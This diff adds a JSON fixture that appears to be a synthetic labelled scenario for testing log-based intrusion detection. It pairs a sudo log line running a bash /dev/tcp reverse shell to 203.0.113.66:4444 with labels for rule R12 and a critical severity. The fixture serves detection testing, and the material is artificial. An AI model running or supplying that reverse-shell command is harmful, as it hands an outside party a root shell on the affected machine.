@@ -1,0 +1,47 @@
+{
+ "schema_version": 1,
+ "id": "atk-025-reverse-shell-via-sudo",
+ "title": "Reverse shell started through sudo",
+ "description": "sudo runs bash -c with a /dev/tcp reverse shell.",
+ "tags": [
+  "execution"
+ ],
+ "source": "synthetic",
+ "start": "2026-11-02T10:00:00+00:00",
+ "servers": [
+  "web-1"
+ ],
+ "tenant_config": {},
+ "events": [
+  {
+   "server": "web-1",
+   "offset_s": 0.0,
+   "line": "<85>1 2026-11-02T10:00:00.000000+00:00 srv-web-1 sudo - - -    alice : PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/bash -c bash -i >& /dev/tcp/203.0.113.66/4444 0>&1"
+  },
+  {
+   "server": "web-1",
+   "offset_s": 0.068,
+   "line": "<86>1 2026-11-02T10:00:00.068000+00:00 srv-web-1 sudo - - - pam_unix(sudo:session): session opened for user root(uid=0) by alice(uid=1000)"
+  }
+ ],
+ "labels": {
+  "verdict": "malicious",
+  "expected_rules": [
+   "R12"
+  ],
+  "incidents": [
+   {
+    "rules": [
+     "R12"
+    ],
+    "severity": "critical",
+    "playbook": "contain_execution"
+   }
+  ],
+  "severity": "critical",
+  "playbook": "contain_execution",
+  "notes": "",
+  "labeled_by": "generator",
+  "labeled_at": "2026-11-29"
+ }
+}
